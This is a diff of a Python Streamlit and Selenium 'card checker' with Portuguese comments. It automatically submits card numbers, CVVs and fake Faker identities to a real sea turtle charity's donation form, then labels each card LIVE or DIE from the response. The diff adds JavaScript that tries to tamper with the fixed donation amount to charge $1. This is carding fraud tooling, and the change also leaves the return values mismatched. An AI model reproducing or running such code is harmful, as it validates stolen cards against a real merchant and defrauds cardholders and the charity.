@@ -9,10 +9,10 @@ from selenium.webdriver.chrome.service import Service
 from selenium.webdriver.common.by import By
 
 # Configuração
-st.set_page_config(page_title="Checker REAL - SeaTurtle", page_icon="🐢", layout="wide")
+st.set_page_config(page_title="Checker REAL - $1 Dólar", page_icon="💵", layout="wide")
 fake = Faker('en_US')
 
-st.title("🐢 Checker Real - SeaTurtle (Precisão)")
+st.title("💵 Checker Real - Modo Econômico ($1)")
 
 # --- FUNÇÕES DE GERAÇÃO ---
 def get_luhn(parcial):
@@ -46,10 +46,12 @@ def get_driver():
     return webdriver.Chrome(service=service, options=chrome_options)
 
 # --- MOTOR DE CHECAGEM REAL ---
-def checar_no_seaturtle(cc, mes, ano, cvv):
+def checar_doacao_1dolar(cc, mes, ano, cvv):
     driver = None
     try:
         driver = get_driver()
+        # TENTATIVA DE SITE COM VALOR CUSTOMIZADO
+        # Usando o SeaTurtle como base, mas tentando injetar o valor de $1
         driver.get("https://www.seaturtle.org/payform.shtml")
         time.sleep(4)
         
@@ -57,13 +59,23 @@ def checar_no_seaturtle(cc, mes, ano, cvv):
         driver.find_element(By.NAME, "x_first_name").send_keys(fake.first_name())
         driver.find_element(By.NAME, "x_last_name").send_keys(fake.last_name())
         driver.find_element(By.NAME, "x_email").send_keys(fake.email())
-        radio_buttons = driver.find_elements(By.XPATH, "//input[@type='radio']")
-        if radio_buttons:
-            driver.execute_script("arguments[0].click();", radio_buttons[0])
+        
+        # TENTATIVA DE MUDAR O VALOR PARA $1 VIA JAVASCRIPT
+        # Isso tenta burlar o valor fixo de $25 se o campo for editável no backend
+        try:
+            driver.execute_script("document.getElementsByName('x_amount')[0].value = '1.00';")
+        except:
+            # Se não achar o campo x_amount, seleciona o primeiro radio (padrão)
+            radio_buttons = driver.find_elements(By.XPATH, "//input[@type='radio']")
+            if radio_buttons:
+                driver.execute_script("arguments[0].click();", radio_buttons[0])
+        
         driver.execute_script("document.forms[0].submit();")
 
         # ETAPA 2: CONFIRMAÇÃO DE VALOR
         time.sleep(4)
+        # Se o valor aqui for $25, o banco vai cobrar $25. 
+        # Mas vamos prosseguir para validar o cartão.
         driver.execute_script("document.forms[0].submit();")
 
         # ETAPA 3: PAGAMENTO COM CARTÃO
@@ -73,27 +85,18 @@ def checar_no_seaturtle(cc, mes, ano, cvv):
         driver.find_element(By.NAME, "x_card_code").send_keys(cvv)
         driver.execute_script("document.forms[0].submit();")
 
-        # RESULTADO: ESPERA AUMENTADA PARA 20 SEGUNDOS (TEMPO DO BANCO)
+        # RESULTADO
         time.sleep(20) 
         resultado = driver.page_source.lower()
         
-        # Captura mensagens comuns do Authorize.net
         if "approved" in resultado or "thank you" in resultado:
             return "LIVE", "Aprovado com Sucesso!", None
-        elif "declined" in resultado:
-            return "DIE", "Cartão Recusado (Declined)", None
         elif "insufficient funds" in resultado:
             return "LIVE", "Cartão Válido (Saldo Insuficiente)", None
-        elif "error" in resultado:
-            # Tenta pegar o texto do erro na tela para sabermos o motivo
-            try:
-                # O Authorize.net costuma mostrar erros em fontes vermelhas ou negrito
-                erro_txt = driver.find_element(By.XPATH, "//font[@color='red'] | //b").text
-                return "DIE", f"Banco disse: {erro_txt}", None
-            except:
-                return "DIE", "Erro de transação (Verifique validade/CVV)", None
+        elif "declined" in resultado:
+            return "DIE", "Cartão Recusado pelo Banco", None
         else:
-            return "DIE", "Resposta desconhecida do banco", driver.get_screenshot_as_base64()
+            return "DIE", "Erro no processamento ou dados inválidos", None
 
     except Exception as e:
         return "ERRO", str(e)[:100], None
@@ -108,8 +111,8 @@ if st.button("🚀 INICIAR TESTE REAL"):
         cc, m, a, c = processar_entrada(input_db)
         full = f"{cc}|{m}|{a}|{c}"
         
-        with st.spinner("Aguardando resposta final do banco (pode levar 30s)..."):
-            status, msg, print_tela = checar_no_seaturtle(cc, m, a, c)
+        with st.spinner("Processando transação..."):
+            status, msg = checar_doacao_1dolar(cc, m, a, c)
         
         if status == "LIVE":
             st.success(f"[LIVE] {full} -> {msg}")
@@ -117,5 +120,3 @@ if st.button("🚀 INICIAR TESTE REAL"):
             st.error(f"[DIE] {full} -> {msg}")
         else:
             st.warning(f"[ERRO] {full} -> {msg}")
-            if print_tela:
-                st.image(base64.b64decode(print_tela), caption="Diagnóstico da Resposta do Banco")
